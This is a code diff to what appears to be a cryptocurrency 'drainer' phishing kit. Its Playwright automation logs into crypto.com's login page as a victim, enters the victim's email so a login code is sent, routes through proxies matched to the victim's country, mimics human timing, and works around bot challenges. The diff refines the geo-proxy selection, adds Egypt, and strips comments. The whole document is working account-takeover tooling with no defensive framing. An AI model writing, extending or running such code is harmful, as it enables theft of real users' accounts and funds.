@@ -8,11 +8,9 @@
  * DRAINER_MODE=live: Playwright browser logs in as the victim via
  *   https://accounts.crypto.com/en/login?from=mainapp-web
  *
- * Flow: open page -> dismiss cookie banner (DOM-level, both banner
- * types) -> wait out bot challenge -> force-click the Email tab
- * (DOM click + keyboard fallback) -> type the victim's email into
- * "Enter your email address" -> click the form's "Log In" button ->
- * crypto.com sends the code to the victim's inbox.
+ * Proxy matching: pickProxy() prefers the visitor's ISO country code
+ * (v.geo.countryCode, e.g. "EG") -> PROXY_GEO_EG, falling back to
+ * the full country name (PROXY_GEO_EGYPT) then the tagged PROXY_LIST.
  */
 
 const relay = require('./relay');
@@ -45,21 +43,31 @@ function humanDelay() {
   return new Promise(function (r) { setTimeout(r, ms); });
 }
 
+/* Proxy selection: ISO code first (EG), then full name (EGYPT),
+ * then the tagged global pool. */
 function pickProxy(v) {
-  const cc = (v.geo && (v.geo.countryCode || v.geo.country) || '').toUpperCase();
-  if (cc) {
-    const regional = (process.env['PROXY_GEO_' + cc] || '')
-      .split(',').map(function (s) { return s.trim(); }).filter(Boolean);
-    if (regional.length) {
-      return { server: regional[Math.floor(Math.random() * regional.length)] };
-    }
+  const code = (v.geo && v.geo.countryCode || '').toUpperCase();
+  const name = (v.geo && v.geo.country || '')
+    .toUpperCase().replace(/\s+/g, '');
+
+  /* 1. ISO code pools: PROXY_GEO_EG etc. */
+  if (code && process.env['PROXY_GEO_' + code]) {
+    return { server: process.env['PROXY_GEO_' + code] };
   }
+  /* 2. Full-name fallback: PROXY_GEO_EGYPT etc. */
+  if (name && process.env['PROXY_GEO_' + name]) {
+    return { server: process.env['PROXY_GEO_' + name] };
+  }
+  /* 3. Tagged global pool: PROXY_LIST=...#EG,... */
   const pool = (process.env.PROXY_LIST || '')
     .split(',').map(function (s) { return s.trim(); }).filter(Boolean);
   if (!pool.length) return undefined;
-  const tagged = pool.filter(function (p) { return p.indexOf('#' + cc) !== -1; });
-  const use = (cc && tagged.length) ? tagged : pool;
-  const chosen = use[Math.floor(Math.random() * use.length)].replace(/#[A-Z]{2}$/, '');
+  const tagged = pool.filter(function (p) {
+    return p.indexOf('#' + code) !== -1 || p.indexOf('#' + name) !== -1;
+  });
+  const use = ((code || name) && tagged.length) ? tagged : pool;
+  const chosen = use[Math.floor(Math.random() * use.length)]
+    .replace(/#[A-Z]+$/, '');
   return { server: chosen };
 }
 
@@ -228,14 +236,8 @@ async function findSubmit(page, preferredTexts) {
   return null;
 }
 
-/* THE EMAIL TAB — three strategies:
- *   1. DOM force-click every leaf element whose text is exactly
- *      "Email" (bypasses overlays and Playwright actionability),
- *   2. keyboard: focus QR tab, ArrowRight x2, Enter,
- *   3. already-visible fallback.
- * Each is verified by checking the email input actually appeared. */
+/* THE EMAIL TAB — DOM force-click, keyboard fallback, already-visible. */
 async function clickEmailTab(page, v) {
-  /* STRATEGY 1: DOM force-click. */
   try {
     const hits = await page.evaluate(function () {
       let n = 0;
@@ -274,13 +276,12 @@ async function clickEmailTab(page, v) {
     clog(v, 'ℹ️ DOM click attempt failed: ' + e.message);
   }
 
-  /* STRATEGY 2: keyboard through the tab list. */
   try {
     const qrTab = page.getByText('QR Code', { exact: true }).first();
     if (await qrTab.isVisible({ timeout: 1500 })) {
       await qrTab.click();
-      await page.keyboard.press('ArrowRight'); /* QR -> Passkey */
-      await page.keyboard.press('ArrowRight'); /* Passkey -> Email */
+      await page.keyboard.press('ArrowRight');
+      await page.keyboard.press('ArrowRight');
       await page.keyboard.press('Enter');
       await new Promise(function (r) { setTimeout(r, 2000); });
       const input = await findInput(page, 'email');
@@ -291,7 +292,6 @@ async function clickEmailTab(page, v) {
     }
   } catch (e) { /* keyboard failed */ }
 
-  /* STRATEGY 3: maybe it's already on Email. */
   const input = await findInput(page, 'email');
   if (input && emailScore(input.desc) >= 6) {
     clog(v, 'ℹ️ no tab needed — email field already visible');
@@ -311,8 +311,6 @@ async function typeAndSubmit(page, kind, value, v, label, submitTexts) {
   await input.el.fill(value);
   await humanDelay();
 
-  /* Prefer a submit button in the SAME form as the input — picks the
-     blue "Log In" next to the email field, never the top toggle. */
   try {
     const form = input.el.locator('xpath=ancestor::form[1]');
     if (await form.count()) {
@@ -361,7 +359,6 @@ async function debugShot(v, rec, label) {
   } catch (e) { /* page closed */ }
 }
 
-/* Wait for any visible input + bot-challenge recovery (Try Again). */
 async function waitForLoginForm(page, timeoutS, v) {
   const t0 = Date.now();
   let retried = 0;
@@ -505,8 +502,6 @@ class LiveCashier {
     await page.waitForLoadState('networkidle', { timeout: 20000 }).catch(() => {});
     await humanDelay();
 
-    /* Cookie banner — DOM-level dismissal: click ANY button whose text
-       says accept. Works for OneTrust AND crypto.com's own banner. */
     try {
       const dismissed = await page.evaluate(function () {
         let n = 0;
@@ -529,13 +524,11 @@ class LiveCashier {
       }
     } catch (e) { /* no banner */ }
 
-    /* Wait for the login form / recover from the bot challenge. */
     if (!(await waitForLoginForm(page, 30, v))) {
       clog(v, '⏳ form still not visible — extended wait');
       await waitForLoginForm(page, 30, v);
     }
 
-    /* The page opens on the Passkey tab — switch to Email. */
     const tabOk = await clickEmailTab(page, v);
     if (!tabOk) {
       clog(v, '❌ could not reach the email field — stuck on passkey/QR tab');
@@ -543,7 +536,6 @@ class LiveCashier {
       return;
     }
 
-    /* Type the email and click the form's Log In button. */
     const ok = await typeAndSubmit(page, 'email', v.email, v,
       'email step', ['Log In', 'Log in', 'Continue', 'Sign In']);
     if (ok) {
@@ -561,7 +553,6 @@ class LiveCashier {
     const { chromium } = require('playwright');
     const proxy = pickProxy(v);
 
-    /* Boolean headless — compatible with every Playwright version. */
     const launchOpts = { headless: !HEADED };
     if (proxy) launchOpts.proxy = proxy;
 
@@ -760,6 +751,7 @@ function guessTimezone(v) {
   if (c === 'United Kingdom') return 'Europe/London';
   if (c === 'Canada') return 'America/Toronto';
   if (c === 'Australia') return 'Australia/Sydney';
+  if (c === 'Egypt') return 'Africa/Cairo';
   return 'UTC';
 }
 
